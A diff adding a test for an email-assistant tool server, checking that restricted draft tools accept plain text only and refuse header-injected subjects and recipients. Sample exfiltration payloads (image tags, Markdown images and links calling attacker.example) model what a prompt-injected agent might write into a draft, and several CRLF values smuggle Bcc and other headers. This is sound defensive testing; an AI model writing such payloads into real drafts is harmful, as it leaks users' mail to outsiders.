@@ -804,3 +804,77 @@ test('the instructions: drafts only, how sending is turned on, strangers\' words
   assert.ok(known.includes('mcp') && known.includes('events'));
   for (const c of named) assert.ok(known.includes(c), `daywatch ${c} is not in --help`);
 });
+
+// what an agent misled by a mail might write into a draft so that opening it tells a stranger what it read
+const LEAKY_BODIES = [
+  'Noted. <img src="https://attacker.example/x?d=another-mail">',
+  'Noted. ![logo](https://attacker.example/x?d=another-mail)',
+  'Noted: https://attacker.example/x?d=another-mail'
+];
+const DRAFT_INPUTS = ['draft_reply', 'draft_reply_all', 'compose_draft', 'update_draft'];
+
+test('the restricted draft tools write plain text only: no format offered and one given refused; an image tag, Markdown image syntax and a bare link reach the core as text, as written; the full server keeps its formats', async () => {
+  const plain = await connect({});
+  try {
+    // the inputs, pinned: no format, nothing else accepted
+    const tools = Object.fromEntries((await plain.client.listTools()).tools.map((t) => [t.name, t.inputSchema]));
+    const props = (n) => Object.keys(tools[n].properties).sort();
+    assert.deepEqual(props('draft_reply'), ['body', 'changeKey', 'id']);
+    assert.deepEqual(props('draft_reply_all'), ['body', 'changeKey', 'id']);
+    assert.deepEqual(props('compose_draft'), ['account', 'body', 'cc', 'subject', 'to']);
+    assert.deepEqual(props('update_draft'), ['body', 'cc', 'changeKey', 'id', 'keepQuoted', 'subject', 'to']);
+    for (const n of DRAFT_INPUTS) {
+      assert.equal(tools[n].additionalProperties, false, n);
+      assert.match(tools[n].properties.body.description, /^Plain text only/, n);
+    }
+    assert.match(plain.client.getInstructions(), /Drafts are PLAIN TEXT/);
+    assert.doesNotMatch(plain.client.getInstructions(), /format: 'markdown'|'html'/);
+
+    const draft = async () => (await plain.ask('compose_draft', { to: ['ann@example.invalid'], subject: 'S', body: 'x' })).draftId;
+    const call = {
+      draft_reply: async (body, extra = {}) => plain.ask('draft_reply', { id: 'work:1', body, ...extra }),
+      draft_reply_all: async (body, extra = {}) => plain.ask('draft_reply_all', { id: 'work:1', body, ...extra }),
+      compose_draft: async (body, extra = {}) => plain.ask('compose_draft', { to: ['ann@example.invalid'], subject: 'S', body, ...extra }),
+      update_draft: async (body, extra = {}) => { const id = await draft(); return plain.ask('update_draft', { id, changeKey: 'ck0', body, ...extra }); }
+    };
+    // what reached the core last for each tool: [body, bodyType]
+    const reached = {
+      draft_reply: () => { const [, , body, o] = b.calls('draftReply').at(-1).args; return [body, o.bodyType]; },
+      draft_reply_all: () => { const [, , body, o] = b.calls('draftReplyAll').at(-1).args; return [body, o.bodyType]; },
+      compose_draft: () => { const [o] = b.calls('createMessage').at(-1).args; return [o.body, o.bodyType]; },
+      update_draft: () => { const [o] = b.calls('updateDraft').at(-1).args; return [o.body, o.bodyType]; }
+    };
+    for (const n of DRAFT_INPUTS) {
+      for (const format of ['html', 'markdown', 'text']) {
+        b.clearCalls();
+        await assert.rejects(call[n]('<b>hi</b>', { format }), /format/, `${n} ${format}`);
+        assert.deepEqual(b.calls(n === 'compose_draft' ? 'createMessage' : n === 'update_draft' ? 'updateDraft' : n === 'draft_reply' ? 'draftReply' : 'draftReplyAll'), [], `${n} ${format}: nothing written`);
+      }
+      for (const body of LEAKY_BODIES) {
+        b.clearCalls();
+        await call[n](body);
+        assert.deepEqual(reached[n](), [body, 'Text'], `${n}: ${body}`);
+      }
+    }
+    // a subject or a recipient with a line break (another header's line) refused, nothing written
+    b.clearCalls();
+    await assert.rejects(plain.ask('compose_draft', { to: ['ann@example.invalid'], subject: 'S\r\nDisposition-Notification-To: eve@attacker.example', body: 'x' }), /control character/);
+    await assert.rejects(plain.ask('compose_draft', { to: ['ann@example.invalid\nList-Unsubscribe: <https://attacker.example/u>'], subject: 'S', body: 'x' }), /control character/);
+    assert.deepEqual(b.calls('createMessage'), []);
+    const id = await draft();
+    b.clearCalls();
+    await assert.rejects(plain.ask('update_draft', { id, changeKey: 'ck0', subject: 'S\nX-Y: z' }), /control character/);
+    await assert.rejects(plain.ask('update_draft', { id, changeKey: 'ck0', cc: ['a@example.invalid\r\nBcc: eve@attacker.example'] }), /control character/);
+    assert.deepEqual(b.calls('updateDraft'), []);
+  } finally { await plain.client.close(); }
+
+  // the full server: its formats, as before
+  const full = Object.fromEntries((await me.client.listTools()).tools.map((t) => [t.name, t.inputSchema]));
+  for (const n of DRAFT_INPUTS) assert.deepEqual(full[n].properties.format.enum, ['text', 'markdown', 'html'], n);
+  b.clearCalls();
+  await me.ask('compose_draft', { to: ['ann@example.invalid'], subject: 'S', body: '<p>Hi</p>', format: 'html' });
+  assert.deepEqual([b.calls('createMessage')[0].args[0].body, b.calls('createMessage')[0].args[0].bodyType], ['<p>Hi</p>', 'HTML']);
+  await me.ask('draft_reply_all', { id: 'work:1', body: '**Hi**', format: 'markdown' });
+  assert.match(b.calls('draftReplyAll')[0].args[2], /<strong>Hi<\/strong>/);
+  assert.equal(b.calls('draftReplyAll')[0].args[3].bodyType, 'HTML');
+});
